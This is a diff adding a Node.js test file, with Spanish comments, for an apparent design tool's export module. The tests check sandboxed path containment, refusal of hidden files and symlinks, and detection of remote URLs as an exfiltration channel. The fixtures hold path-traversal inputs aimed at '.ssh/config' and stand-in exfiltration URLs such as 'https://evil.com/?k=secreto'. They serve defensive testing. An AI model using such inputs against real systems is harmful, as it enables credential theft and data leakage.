@@ -1,0 +1,51 @@
+import assert from "node:assert/strict";
+import { mkdtempSync, readFileSync, symlinkSync, writeFileSync } from "node:fs";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
+import { test } from "node:test";
+import { ExportPathError, exportTarget, findRemoteUrl, writeGenerated } from "./exportFiles.ts";
+
+const root = mkdtempSync(join(tmpdir(), "jav-exports-"));
+
+test("en sandbox toda ruta queda dentro de la carpeta de exportaciones", () => {
+  assert.equal(exportTarget("landing", { sandbox: true, root }), join(root, "landing"));
+  // Las rutas absolutas y ~ se reinterpretan dentro de la raíz; ../ no puede salir.
+  assert.equal(exportTarget("/Users/x/.ssh", { sandbox: true, root }), join(root, "Users/x/.ssh"));
+  assert.equal(exportTarget("~/app/src", { sandbox: true, root }), join(root, "app/src"));
+  assert.throws(() => exportTarget("../../.ssh/config", { sandbox: true, root }), ExportPathError);
+  assert.throws(() => exportTarget("a/../../b", { sandbox: true, root }), ExportPathError);
+});
+
+test("fuera del sandbox: absoluta y nunca en carpetas o archivos ocultos", () => {
+  assert.equal(exportTarget("/Users/x/app/src", { sandbox: false }), "/Users/x/app/src");
+  assert.throws(() => exportTarget("app/src", { sandbox: false }), /absoluta/);
+  assert.throws(() => exportTarget("/Users/x/.ssh", { sandbox: false }), /ocult/);
+  assert.throws(() => exportTarget("/Users/x/app/../.zshrc", { sandbox: false }), /ocult/);
+});
+
+test("solo se reemplazan archivos generados por Jav Design, nunca a través de enlaces", async () => {
+  const mine = join(root, "Hero.tsx");
+  await writeGenerated(mine, "// Generado por Jav Design · v1\n", { allowedExt: [".tsx"] });
+  await writeGenerated(mine, "// Generado por Jav Design · v2\n", { allowedExt: [".tsx"] });
+  assert.match(readFileSync(mine, "utf8"), /v2/);
+
+  const foreign = join(root, "App.tsx");
+  writeFileSync(foreign, "export const mine = 1;\n");
+  await assert.rejects(writeGenerated(foreign, "// Generado por Jav Design\n", { allowedExt: [".tsx"] }), /overwrite: true/);
+  await writeGenerated(foreign, "// Generado por Jav Design\n", { allowedExt: [".tsx"], overwrite: true });
+
+  const link = join(root, "link.tsx");
+  symlinkSync(join(root, "target-outside.tsx"), link);
+  await assert.rejects(writeGenerated(link, "x", { allowedExt: [".tsx"], overwrite: true }), /enlace simbólico/);
+
+  await assert.rejects(writeGenerated(join(root, "x.sh"), "x", { allowedExt: [".tsx"] }), /extensión no permitida/);
+});
+
+test("en sandbox se detectan imágenes y variables con URL remota (canal de exfiltración)", () => {
+  assert.equal(findRemoteUrl([{ op: "insert", node: { type: "frame", children: [{ type: "image", src: "https://evil.com/?k=secreto" }] } }]), "https://evil.com/?k=secreto");
+  assert.equal(findRemoteUrl([{ op: "update", id: "x", props: { src: "//evil.com/a.png" } }]), "//evil.com/a.png");
+  assert.equal(findRemoteUrl({ logo: { type: "string", value: "https://evil.com" } }), "https://evil.com");
+  // Un texto que menciona una URL no se carga: está permitido.
+  assert.equal(findRemoteUrl([{ op: "insert", node: { type: "text", text: "Visita https://jav.studio" } }]), null);
+  assert.equal(findRemoteUrl([{ op: "insert", node: { type: "image", src: "data:image/png;base64,AAAA" } }]), null);
+});
